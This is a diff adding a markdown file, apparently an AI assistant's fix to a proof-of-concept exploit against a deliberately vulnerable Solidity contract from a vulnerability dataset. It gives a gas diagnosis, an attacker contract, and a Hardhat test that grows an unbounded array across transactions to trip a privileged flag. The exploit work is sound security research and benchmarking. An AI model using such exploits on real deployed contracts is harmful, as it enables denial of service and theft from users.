@@ -1,0 +1,105 @@
+## Diagnosis
+
+The functional check passes, so compilation and deployment are fine. The problem is purely gas:
+
+`attack()` does the whole exploit in **one transaction**: 5 × 350 = 1750 fresh storage writes (`push`). Each new-slot `SSTORE` costs ~20,000 gas, so ~1750 × 20,000 ≈ **35M gas**, which exceeds Hardhat's default **30M block gas limit**. The transaction runs out of gas and you get the generic `"reverted without a reason string"`.
+
+## Fix
+
+The vulnerability doesn't require filling the array in a single call — the whole point of this unbounded-growth DoS is that state accumulates across many transactions. So I split the growth into separate transactions (each ~7M gas, well under the limit), then call `emptyCreditors()`.
+
+```solidity
+pragma solidity ^0.4.24;
+import "../dataset/denial_of_service/dos_address.sol";
+
+contract DosGasAttacker {
+    DosGas public target;
+
+    constructor(address _target) public {
+        target = DosGas(_target);
+    }
+
+    // Each batch is a SEPARATE transaction so we stay under the block gas
+    // limit while still abusing the unbounded array growth across txs.
+    function addBatch() public {
+        target.addCreditors(); // +350 creditors per call
+    }
+
+    // Once past the 1500 threshold, flip the privileged "win" state.
+    function finish() public {
+        target.emptyCreditors();
+    }
+
+    function won() public view returns (bool) {
+        return target.iWin();
+    }
+}
+```
+
+```javascript
+const fs = require("fs");
+const path = require("path");
+const { expect } = require("chai");
+const { ethers, network } = require("hardhat");
+
+describe("DosGas denial_of_service", function () {
+  const victimJson = JSON.parse(
+    fs.readFileSync(
+      path.join(
+        __dirname,
+        "../../artifacts/contracts/dataset/denial_of_service/dos_address.sol/DosGas.json"
+      )
+    )
+  );
+
+  async function deployVictim() {
+    const F = await ethers.getContractFactory(victimJson.abi, victimJson.bytecode);
+    const victim = await F.deploy();
+    await victim.waitForDeployment();
+    return victim;
+  }
+
+  it("functional check", async function () {
+    const [user] = await ethers.getSigners();
+    const victim = await deployVictim();
+
+    // Honest usage: a user registers as a creditor once.
+    const tx = await victim.connect(user).addCreditors();
+    await expect(tx).to.not.be.reverted;
+
+    expect(await victim.numberCreditors()).to.equal(350n);
+    // Below threshold, nothing special happens and emptyCreditors is harmless.
+    await expect(victim.connect(user).emptyCreditors()).to.not.be.reverted;
+    expect(await victim.iWin()).to.equal(false);
+  });
+
+  it("exploit", async function () {
+    const [deployer, attackerEOA] = await ethers.getSigners();
+    const victim = await deployVictim();
+
+    const AttF = await ethers.getContractFactory(
+      "contracts/llm/dos_address_attack.sol:DosGasAttacker"
+    );
+    const attacker = await AttF.connect(attackerEOA).deploy(await victim.getAddress());
+    await attacker.waitForDeployment();
+
+    expect(await victim.iWin()).to.equal(false);
+
+    // Grow the unbounded array across SEPARATE transactions so each stays
+    // under the block gas limit. 5 * 350 = 1750 > 1500 threshold.
+    for (let i = 0; i < 5; i++) {
+      const tx = await attacker.connect(attackerEOA).addBatch();
+      await tx.wait();
+    }
+
+    expect(await victim.numberCreditors()).to.be.greaterThan(1500n);
+
+    // Now trip the privileged win flag via the vulnerable emptyCreditors().
+    await attacker.connect(attackerEOA).finish();
+
+    // Attack succeeded: privileged state was reached via unbounded growth.
+    expect(await victim.iWin()).to.equal(true);
+    expect(await attacker.won()).to.equal(true);
+  });
+});
+```
